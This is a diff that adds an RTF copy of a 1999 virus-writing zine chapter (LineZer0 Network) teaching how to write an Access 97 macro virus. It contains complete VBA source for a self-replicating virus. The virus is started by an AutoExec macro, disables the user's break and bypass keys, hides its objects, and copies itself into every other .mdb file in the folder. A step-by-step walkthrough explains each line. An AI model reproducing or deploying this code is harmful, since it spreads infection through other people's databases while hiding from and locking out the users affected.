@@ -1,0 +1,206 @@
+{\rtf1\ansi\deff0{\fonttbl{\f0\fmodern\fprq1\fcharset0 Courier New;}}
+{\colortbl ;\red192\green192\blue192;}
+\viewkind4\uc1\pard\cf1\lang3079\f0\fs16 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[\b LineZer0 Network 99\b0 ]=-=\par
+                                                      ?    ?    ?        \par
+                                                        ?  ____  \par
+                                                          /    \\ ?\par
+    \b   A phreaky macro primer v0.1                     \b0 ?  / \\ _  \\  ?\par
+      .by jackie / Metaphase                            ( .\b o o\b0 .  ) ___\par
+                                                      __/   ^    \\/   \\\par
+                                                     /  \\___o____      \\\par
+=-=[ \b Access 97 \b0 ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=\par
+\par
+     .Introduction to Access macros & modules\par
+     .The 'Access' basics\par
+     .The basic Access macro & module\par
+\par
+   [ \b Music\b0  ]\par
+   \par
+     .REM .Single collection\par
+     .Pennywise .Circle of Full\par
+     .Life of Agony .1989-1999\par
+     .Me First and the Gimme Gimmes .Have a ball\par
+\par
+             \par
+\b .Introduction to Access macros & modules\par
+\b0\par
+    Welcome to the Access part.  As you  will see,  coding in Access is not\par
+quite the same as  in other Microsoft applications.  The main difference in\par
+Access is that  we have both macros and modules.  So now I will explain you\par
+the difference  between the two in Access.  Ok like as in normal Word,  etc\par
+macros we store our code in modules  but the normal trigger that we have in\par
+those for example 'Sub AutoOpen()' is not available in Access.  Well, not a\par
+real problem for us because instead of this trigger we use macros. Very im-\par
+portant is just the name of this macro. You may expired it or not so I tell\par
+you, the name has to be 'AutoExec'. Well, it is not sensitive case so...\par
+\par
+    So, basically we need to write a  sub routine for infection in a module\par
+and call it from a macro. ;) It may sounds a bit confusing but is simple as\par
+you will see when you try it. Argh...very important thing I forgot,  Access\par
+does not have any template. ;) Just direct action infection.\par
+\par
+\par
+\b .The 'Access' basics\par
+\b0\par
+    Phew .. you finally reached the basics...well kewl that you are reading\par
+now this  here.  Let's  start.  First install  the Word help  file for VBA,\par
+because it will be a good reference for you. It contains a lot of examples.\par
+If you are not sure about a command, place the cursor on it and press 'F1'.\par
+This will start the  help for this command.  Ok some of the basic  commands\par
+are:\par
+\par
+        Option Compare Database\par
+        Option Explicit\par
+\par
+    Ok, this two commands are default by Access, so do not change them.\par
+\par
+\par
+\tab On Error Resume Next\par
+\par
+    This  command takes care about  all errors that could  happen while our\par
+macro is executed.  If an error happens,  VBA will try to  execute the next\par
+command in our macro. \par
+\par
+\par
+        DoCmd.SetWarnings (0)\par
+\par
+   This command will disable all warnings that access may show on executing\par
+our virus.\par
+\par
+\par
+        SetOption "Show Hidden Objects", False\par
+\par
+    As you will see later, we set the attribute of our modules and macros\par
+to hidden and we disable this option so that hidden objects will not be di-\par
+splayed.\par
+\par
+\par
+        CurrentDb.CreateProperty "AllowSpecialKeys", , False\par
+        CurrentDb.CreateProperty "AllowBreakIntoCode", , False\par
+        CurrentDb.CreateProperty "AllowBypassKey", , False\par
+\par
+    With this commands we disable the possibility that the user breaks into\par
+our code. Disabling ESC and others.  As always, this commands we need to be\par
+very unsuspecious. ;)\par
+\par
+\par
+\b .The basic Access macro & module\par
+\b0\par
+    Welcome to the basic Access macro virus lesson.  First of all we need a\par
+macro with the nice name ' AutoExec ' that executes  the code stored in our\par
+nice module. The command you will need in the macro is this one.\par
+\par
+ RunCode [The name of the sub routine to run]\par
+\par
+    Simple, huh, isn't it? Ok, now we have this one, let us see what would\par
+be the basic code to infect .mdb files (Microsoft Database)\par
+\par
+    Things you have to know: The ' AutoExec ' macro would have this command\par
+inside 'RunCode InfectThisShit()' and the module would be named 'OurModule'\par
+so that's all for now. ;)\par
+\par
+\i ---[ code starts here ]----------------------------------------------------\par
+\i0\par
+Function  InfectTheShit()\par
+On Error Resume Next\par
+\par
+CurrentDb.CreateProperty "AllowSpecialKeys", , False\par
+CurrentDb.CreateProperty "AllowBreakIntoCode", , False\par
+CurrentDb.CreateProperty "AllowBypassKey", , False\par
+Application.SetOption "Show Hidden Objects", False\par
+\par
+PossibleFile = Dir("*.mdb", vbNormal)\par
+\par
+Do While PossibleFile <> ""\par
+\par
+ If CurDir & "\\" & PossibleFile <> CurrentDb.Name Then\par
+\par
+  DoCmd.TransferDatabase acExport, "Microsoft Access", PossibleFile, _\par
+   acMacro, "AutoExec", "AutoExec"\par
+  DoCmd.TransferDatabase acExport, "Microsoft Access", PossibleFile, _\par
+   acModule, "OurModule", "OurModule"\par
+ End If\par
+\par
+PossibleFile = Dir()\par
+\par
+Loop\par
+\par
+End Function\par
+\par
+\i ---[ code ends here ]------------------------------------------------------\par
+\i0\par
+    As always, I will walk now through the code step by step. Wasn't that a\par
+song from NKOTB? (muahahahaha X-D)\par
+\par
+---------------------------------------------------------------------------\par
+Function  InfectTheShit()\par
+On Error Resume Next\par
+---------------------------------------------------------------------------\par
+\par
+    Here we go, name of the function, important, we just have functions in\par
+Access, is called 'InfectTheShit'. With the second command we catch all er-\par
+rors that may happen.\par
+\par
+---------------------------------------------------------------------------\par
+CurrentDb.CreateProperty "AllowSpecialKeys", , False\par
+CurrentDb.CreateProperty "AllowBreakIntoCode", , False\par
+CurrentDb.CreateProperty "AllowBypassKey", , False\par
+Application.SetOption "Show Hidden Objects", False\par
+---------------------------------------------------------------------------\par
+\par
+    Bah,  as I told you above,  this command will disable  all kind of keys\par
+that the user may can  use to break into our virus execution.  The last one\par
+turns the Access internal function to show hidden objects off.\par
+\par
+---------------------------------------------------------------------------\par
+PossibleFile = Dir("*.mdb", vbNormal)\par
+---------------------------------------------------------------------------\par
+\par
+    Have you ever tried assembler? Yeah? Then this would remind you on 4eh/\par
+4fh Find First/Next stuff. ;) Here we store the name of the first matching\par
+.mdb file into the variable 'PossibleFile'.\par
+\par
+---------------------------------------------------------------------------\par
+Do While PossibleFile <> ""\par
+---------------------------------------------------------------------------\par
+\par
+    If we found a file then do the loop again.\par
+\par
+---------------------------------------------------------------------------\par
+If CurDir & "\\" & PossibleFile <> CurrentDb.Name Then\par
+---------------------------------------------------------------------------\par
+\par
+    Here we check if the name of the file we want to infect isn't the file\par
+that is currently executing our virus.\par
+\par
+---------------------------------------------------------------------------\par
+DoCmd.TransferDatabase acExport, "Microsoft Access", PossibleFile, _\par
+ acMacro, "AutoExec", "AutoExec"\par
+DoCmd.TransferDatabase acExport, "Microsoft Access", PossibleFile, _\par
+ acModule, "OurModule", "OurModule"\par
+---------------------------------------------------------------------------\par
+\par
+    With this one we transfer our virus stuff from one database to another.\par
+First the macro then the module. You see, easy ;)\par
+\par
+---------------------------------------------------------------------------\par
+PossibleFile = Dir()\par
+\par
+Loop\par
+\par
+End Function\par
+---------------------------------------------------------------------------\par
+\par
+    After we infected one,  we check for the next matching  file as you can\par
+see it will be stored  again in our variable ' PossibleFile '.  Now we jump\par
+back to our  loop that checks if  the file is ok or not.  The last one ends\par
+the function.\par
+\par
+    Hehe, that was a short chapter, wasn't it?  But full of information and\par
+wisedom, at least ;) Now we put spotlight on MS Project!\par
+\par
+                            -End Of Part#5-\par
+\par
+=-=[\b EOF\b0 ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[\b LineZer0 Network 99\b0 ]=-=\par
+}
+ 
